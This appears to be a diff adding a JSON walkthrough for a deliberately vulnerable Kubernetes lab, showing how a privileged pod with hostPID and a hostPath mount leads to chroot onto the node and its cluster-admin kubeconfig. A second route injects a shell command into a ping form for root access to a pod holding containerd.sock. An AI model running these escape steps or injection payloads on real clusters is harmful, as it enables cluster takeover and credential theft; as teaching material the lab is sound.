@@ -1,0 +1,38 @@
+[
+  {
+    "title": "Enter the privileged pod",
+    "cmd": "kubectl exec -it deploy/system-monitor-deployment -- bash",
+    "see": "A root prompt. The next commands run inside the pod.",
+    "why": "Simulates an attacker who got a shell in this pod."
+  },
+  {
+    "title": "See the node's processes (hostPID)",
+    "cmd": "ps -e | grep -E 'kubelet|containerd$'",
+    "see": "`kubelet` and `containerd`: processes of the node, not of this container.",
+    "why": "A normal container sees only its own processes."
+  },
+  {
+    "title": "See the node's disk (hostPath /)",
+    "cmd": "ls /host-system",
+    "see": "`bin boot etc home ... var`: the node's root filesystem.",
+    "why": "Everything on the server is now readable and writable."
+  },
+  {
+    "title": "Become the node",
+    "cmd": "chroot /host-system bash\nls /var/lib/kubelet/pki\nls /etc/kubernetes/",
+    "see": "Kubelet certificates, and on our single control-plane node even `admin.conf` and `super-admin.conf`.",
+    "why": "`admin.conf` is a cluster-admin kubeconfig: one weak pod became the whole cluster. Type `exit` twice to leave."
+  },
+  {
+    "title": "Second route: command injection into a pod with the runtime socket",
+    "cmd": "kubectl port-forward --address 127.0.0.1 svc/health-check-service 1231:80",
+    "see": "Open http://127.0.0.1:1231 and enter `127.0.0.1 -c 1; id; hostname`. The page shows `uid=0(root)` and the pod's name.",
+    "why": "A web bug gave root in a privileged pod that holds `containerd.sock`: control of every container on the node. Keep `-c 1` or ping runs forever."
+  },
+  {
+    "title": "Confirm the socket is there",
+    "cmd": "kubectl exec deploy/health-check-deployment -- ls -l /custom/containerd/containerd.sock",
+    "see": "A socket file (`srw-rw----`).",
+    "why": "With a client such as `ctr` or `crictl` an attacker would list and enter every container."
+  }
+]
